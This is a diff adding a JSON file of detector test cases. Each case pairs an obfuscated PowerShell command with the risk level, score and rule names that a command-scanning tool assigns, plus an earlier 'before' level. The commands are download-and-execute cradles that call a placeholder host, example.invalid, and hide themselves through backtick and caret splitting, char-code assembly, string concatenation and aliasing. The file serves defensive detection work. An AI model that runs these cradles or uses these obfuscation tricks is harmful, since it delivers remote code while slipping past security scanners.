@@ -1,0 +1,177 @@
+[
+ {
+  "technique": "backtick-split keyword",
+  "command": "powershell i`e`x (New-Object Ne`t.WebClien`t).DownloadString('http://example.invalid/a.ps1')",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "download-run",
+   "fetch-run",
+   "net-code",
+   "shell-address",
+   "fetch-program",
+   "disguise"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "caret-split keyword",
+  "command": "powershell ^i^e^x (New-^Ob^je^ct ^Ne^t.^We^b^C^lie^nt).^D^o^wn^loa^d^S^tri^ng^('http://example.invalid/a.ps1')",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "run-text",
+   "obfuscated",
+   "dropper-combo",
+   "download-run",
+   "fetch-run",
+   "net-code",
+   "shell-address",
+   "fetch-program",
+   "disguise"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "char-code alias build",
+  "command": "powershell ([char]73+[char]114+[char]109) 'http://example.invalid/a.txt'",
+  "level": "high",
+  "score": 85,
+  "rules": [
+   "shell-address",
+   "fetch",
+   "disguise"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "format operator URL",
+  "command": "powershell iwr ('http://example.{0}/a.txt' -f 'invalid')",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "download",
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "variable concatenation URL",
+  "command": "powershell $u='http://example'; $u+='.invalid/a.ps1'; iex $u",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "run-text",
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "-join char array URL",
+  "command": "powershell iwr (-join ([char]104,[char]116,[char]116,[char]112,[char]58,[char]47,[char]47,[char]101,[char]120,[char]97,[char]109,[char]112,[char]108,[char]101,[char]46,[char]105,[char]110,[char]118,[char]97,[char]108,[char]105,[char]100,[char]47,[char]97,[char]46,[char]116,[char]120,[char]116))",
+  "level": "high",
+  "score": 65,
+  "rules": [
+   "download",
+   "obfuscated",
+   "dropper-combo"
+  ],
+  "before": "high"
+ },
+ {
+  "technique": "double-quoted interpolation",
+  "command": "powershell $p='http'; $d='example.invalid/a.ps1'; iwr \"${p}://${d}\"",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "shell-address",
+   "fetch-program",
+   "disguise"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "alias via Get-Alias",
+  "command": "powershell (Get-Alias iwr).Definition 'http://example.invalid/a.txt'",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "download",
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "string replace URL build",
+  "command": "powershell iwr ('httpXX://example.invalid/a.txt' -replace 'XX',':')",
+  "level": "low",
+  "score": 20,
+  "rules": [
+   "download"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "Get-Variable indirection",
+  "command": "powershell ${iwr} 'http://example.invalid/a.txt'",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "download",
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "substring URL assembly",
+  "command": "powershell $u='http://example.invalid/a.txt'; iwr $u.Substring(0)",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "download",
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "Invoke-Command -ArgumentList",
+  "command": "powershell Invoke-Command -ScriptBlock param($u) iex $u -ArgumentList 'http://example.invalid/a.ps1'",
+  "level": "medium",
+  "score": 45,
+  "rules": [
+   "run-text",
+   "shell-address"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "New-Object alias build",
+  "command": "powershell (New-Object ('Net.WebClien'+'t')).DownloadString('http://example.invalid/a.ps1')",
+  "level": "high",
+  "score": 100,
+  "rules": [
+   "download",
+   "net-code",
+   "shell-address",
+   "fetch-program",
+   "disguise"
+  ],
+  "before": "low"
+ },
+ {
+  "technique": "ForEach-Object method call",
+  "command": "powershell 'http://example.invalid/a.ps1' | ForEach-Object { (New-Object Net.WebClient).DownloadString($_) }",
+  "level": "high",
+  "score": 70,
+  "rules": [
+   "download",
+   "net-code",
+   "shell-address"
+  ],
+  "before": "low"
+ }
+]
